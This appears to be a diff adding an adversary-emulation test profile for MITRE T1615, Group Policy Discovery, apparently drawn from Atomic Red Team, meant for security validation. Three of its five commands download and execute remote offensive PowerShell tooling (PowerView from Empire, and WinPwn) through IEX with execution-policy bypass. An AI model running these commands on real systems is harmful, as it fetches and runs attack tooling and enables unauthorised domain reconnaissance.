@@ -1,0 +1,59 @@
+{
+  "profile_id": "profile_t1615",
+  "name": "T1615: Group Policy Discovery",
+  "tactical_phase": "Discovery",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1615.",
+  "technique_ids": [
+    "T1615"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4,
+    5
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1615",
+      "technique_name": "Group Policy Discovery",
+      "name": "Display group policy information via gpresult",
+      "auto_generated_guid": "0976990f-53b1-4d3f-a185-6df5be429d3b",
+      "executor": "command_prompt",
+      "command": "gpresult /z\n"
+    },
+    {
+      "technique_id": "T1615",
+      "technique_name": "Group Policy Discovery",
+      "name": "Get-DomainGPO to display group policy information via PowerView",
+      "auto_generated_guid": "4e524c4e-0e02-49aa-8df5-93f3f7959b9f",
+      "executor": "powershell",
+      "command": "powershell -nop -exec bypass -c \"IEX (New-Object Net.WebClient).DownloadString('https://github.com/BC-SECURITY/Empire/blob/86921fbbf4945441e2f9d9e7712c5a6e96eed0f3/empire/server/data/module_source/situational_awareness/network/powerview.ps1'); Get-DomainGPO\""
+    },
+    {
+      "technique_id": "T1615",
+      "technique_name": "Group Policy Discovery",
+      "name": "WinPwn - GPOAudit",
+      "auto_generated_guid": "bc25c04b-841e-4965-855f-d1f645d7ab73",
+      "executor": "powershell",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nGPOAudit -noninteractive -consoleoutput"
+    },
+    {
+      "technique_id": "T1615",
+      "technique_name": "Group Policy Discovery",
+      "name": "WinPwn - GPORemoteAccessPolicy",
+      "auto_generated_guid": "7230d01a-0a72-4bd5-9d7f-c6d472bc6a59",
+      "executor": "powershell",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nGPORemoteAccessPolicy -consoleoutput -noninteractive"
+    },
+    {
+      "technique_id": "T1615",
+      "technique_name": "Group Policy Discovery",
+      "name": "MSFT Get-GPO Cmdlet",
+      "auto_generated_guid": "52778a8f-a10b-41a4-9eae-52ddb74072bf",
+      "executor": "powershell",
+      "command": "Get-GPO -Domain $ENV:userdnsdomain #{gpo_param} >> #{gpo_output}"
+    }
+  ]
+}
